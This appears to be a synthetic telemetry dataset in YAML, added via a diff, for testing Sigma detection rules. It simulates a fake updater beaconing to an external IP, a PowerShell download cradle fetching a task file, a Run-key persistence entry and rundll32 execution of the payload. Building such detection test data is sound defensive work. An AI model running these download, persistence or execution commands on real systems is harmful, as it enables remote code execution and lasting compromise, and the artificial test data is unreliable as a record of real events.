@@ -1,0 +1,171 @@
+# Ataque atk-006: beaconing regular desde una estacion a una IP externa
+# (spec B6 §5) — la senal que parece trafico de actualizacion y no lo es.
+#
+# 🔒 Dataset de la pista Sigma (B6). Contra benign-ruido se miden los
+# FP: los escaneres hablan con IPs internas (10.0.9.x), no con 185.x.
+
+- id: ax-006-e01
+  ts: '2026-04-14T07:11:03Z'
+  type: process_creation
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  parent:
+    image: C:\Windows\System32\svchost.exe
+    pid: 1888
+  process:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+    cmdline: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe --check
+  integrity: Medium
+- id: ax-006-e02
+  ts: '2026-04-14T07:11:05Z'
+  type: network_connection
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  process:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+  dst:
+    ip: 185.244.25.99
+    port: 443
+    hostname: cdn-swcheck.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 512
+- id: ax-006-e03
+  ts: '2026-04-14T07:11:50Z'
+  type: network_connection
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  process:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+  dst:
+    ip: 185.244.25.99
+    port: 443
+    hostname: cdn-swcheck.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 512
+- id: ax-006-e04
+  ts: '2026-04-14T07:13:22Z'
+  type: network_connection
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  process:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+  dst:
+    ip: 185.244.25.99
+    port: 443
+    hostname: cdn-swcheck.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 512
+- id: ax-006-e05
+  ts: '2026-04-14T07:14:07Z'
+  type: process_creation
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  parent:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6455
+    cmdline: powershell.exe -nop -c (New-Object Net.WebClient).DownloadString('http://185.244.25.99/task?id=11')
+  integrity: Medium
+- id: ax-006-e06
+  ts: '2026-04-14T07:16:14Z'
+  type: network_connection
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  process:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+  dst:
+    ip: 185.244.25.99
+    port: 443
+    hostname: cdn-swcheck.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 512
+- id: ax-006-e07
+  ts: '2026-04-14T07:16:44Z'
+  type: file_create
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6455
+  file:
+    path: C:\Users\l.ferreyra\AppData\Local\Temp\task-11.dat
+    name: task-11.dat
+- id: ax-006-e08
+  ts: '2026-04-14T07:18:20Z'
+  type: network_connection
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  process:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+  dst:
+    ip: 185.244.25.99
+    port: 443
+    hostname: cdn-swcheck.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 512
+- id: ax-006-e09
+  ts: '2026-04-14T07:19:55Z'
+  type: process_creation
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  parent:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 6511
+    cmdline: cmd.exe /c type C:\Users\l.ferreyra\AppData\Local\Temp\task-11.dat
+  integrity: Medium
+- id: ax-006-e10
+  ts: '2026-04-14T07:20:31Z'
+  type: registry_set
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  process:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: SWCheck
+    data: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+- id: ax-006-e11
+  ts: '2026-04-14T07:22:09Z'
+  type: network_connection
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  process:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+  dst:
+    ip: 185.244.25.99
+    port: 443
+    hostname: cdn-swcheck.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 512
+- id: ax-006-e12
+  ts: '2026-04-14T07:22:47Z'
+  type: process_creation
+  host: OFF-PC-11
+  user: ACME\l.ferreyra
+  parent:
+    image: C:\Users\l.ferreyra\AppData\Local\Temp\updater.exe
+    pid: 6402
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 6544
+    cmdline: rundll32.exe C:\Users\l.ferreyra\AppData\Local\Temp\task-11.dat,Run
+  integrity: Medium
